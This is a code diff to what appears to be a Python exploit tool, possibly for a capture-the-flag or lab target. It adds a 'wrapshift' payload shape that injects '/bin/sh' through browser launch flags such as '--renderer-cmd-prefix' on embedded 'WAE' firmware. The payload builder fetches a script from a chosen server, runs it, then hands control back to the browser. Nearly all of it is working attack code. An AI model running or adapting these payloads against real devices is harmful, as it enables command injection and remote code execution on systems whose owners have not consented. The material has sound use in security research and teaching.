@@ -143,6 +143,16 @@ SHAPES = {
         "nice": (),
         "argv0": True,
     },
+    # The same, but it drops the first argument and names the browser rather
+    # than exec'ing whatever path it was handed. For a firmware whose service
+    # manager hands the child `/usr/bin/content_renderer.service`, a path that
+    # does not exist - which is what WAE 67's own log shows it doing.
+    "wrapshift": {
+        "need": ("--renderer-cmd-prefix='/bin/sh %(flag)s'",),
+        "nice": (),
+        "argv0": True,
+        "shift": True,
+    },
     "gpu": {
         "need": ("--gpu-launcher='/bin/sh %(flag)s'",),
         "nice": (),
@@ -163,7 +173,7 @@ SHAPES = {
 # The quoted ones are still here for `--shape`, because they do work on WAE 72
 # and would be the answer on a firmware that rejects the subprocess path.
 SHAPE_ORDER = ("renderer",)
-EVERY_SHAPE = ("renderer", "wrapped", "gpu", "zygote")
+EVERY_SHAPE = ("renderer", "wrapped", "wrapshift", "gpu", "zygote")
 
 
 def fetch_command(name, server, port, out=SCRIPT_PATH, path="/s", err=None):
@@ -215,7 +225,14 @@ def payload(server, port, cdp_port=9222, gui=BROWSER_BINARY, flag_path=FLAG_PATH
     if shape not in SHAPES:
         raise ValueError("no payload shape called %r" % shape)
     spec = SHAPES[shape]
-    hand_back = 'exec "$@"' if spec["argv0"] else 'exec %s "$@"' % gui
+    if spec.get("shift"):
+        # Whatever the child path was, it is not ours to trust: drop it and
+        # name the browser.
+        hand_back = 'shift;exec %s "$@"' % gui
+    elif spec["argv0"]:
+        hand_back = 'exec "$@"'
+    else:
+        hand_back = 'exec %s "$@"' % gui
     script = ";".join([
         # First, so that a firmware which stores less of this file than was
         # sent still hands the process back: the shell runs out of file, or
